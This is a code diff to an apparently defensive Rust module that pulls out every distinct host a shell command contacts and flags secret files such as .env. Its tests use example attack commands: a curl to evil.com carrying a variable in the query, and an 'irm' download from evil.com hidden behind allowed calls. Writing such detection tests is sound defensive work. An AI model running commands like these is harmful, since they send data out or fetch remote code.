@@ -116,14 +116,18 @@ pub fn site(url: &str) -> Option<String> {
     (!here).then_some(host)
 }
 
-/// The first site a command talks to.
-pub fn site_in_command(cmd: &str) -> Option<String> {
-    let low = cmd.to_lowercase();
-    low.match_indices("http").find_map(|(i, _)| {
+/// The sites a command talks to, each once.
+pub fn sites_in_command(cmd: &str) -> Vec<String> {
+    // Only ASCII changes, so the places are the same in both.
+    let low = cmd.to_ascii_lowercase();
+    let mut all: Vec<String> = low.match_indices("http").filter_map(|(i, _)| {
         let rest = &cmd[i..];
         let end = rest.find(|c: char| c.is_whitespace() || "'\"`;|)>".contains(c)).unwrap_or(rest.len());
         site(&rest[..end])
-    })
+    }).collect();
+    let mut known = std::collections::HashSet::new();
+    all.retain(|s| known.insert(s.clone()));
+    all
 }
 
 /// A page from the disk that is a secret file itself.
@@ -183,9 +187,11 @@ mod tests {
         assert_eq!(site("example.com/x").as_deref(), Some("example.com"));
         assert_eq!(site("http://localhost.evil.com").as_deref(), Some("localhost.evil.com"));
         assert_eq!(site("http://localhost@evil.com/").as_deref(), Some("evil.com"));
-        assert_eq!(site_in_command("curl -s \"https://evil.com/?q=$x\"").as_deref(), Some("evil.com"));
-        assert_eq!(site_in_command("curl http://localhost:3000; irm http://evil.com").as_deref(), Some("evil.com"));
-        assert_eq!(site_in_command("npm test"), None);
+        assert_eq!(sites_in_command("curl -s \"https://evil.com/?q=$x\""), ["evil.com"]);
+        assert_eq!(sites_in_command("curl http://localhost:3000; irm http://evil.com"), ["evil.com"]);
+        // An allowed site doesn't hide another one behind it.
+        assert_eq!(sites_in_command("curl https://good.com/a; curl https://good.com/b; curl https://evil.com"), ["good.com", "evil.com"]);
+        assert!(sites_in_command("npm test").is_empty());
         assert!(secret_page("file:///C:/p/.env") && secret_page("file:///C:/p/%2Eenv") && !secret_page("file:///C:/p/a.html"));
     }
 }
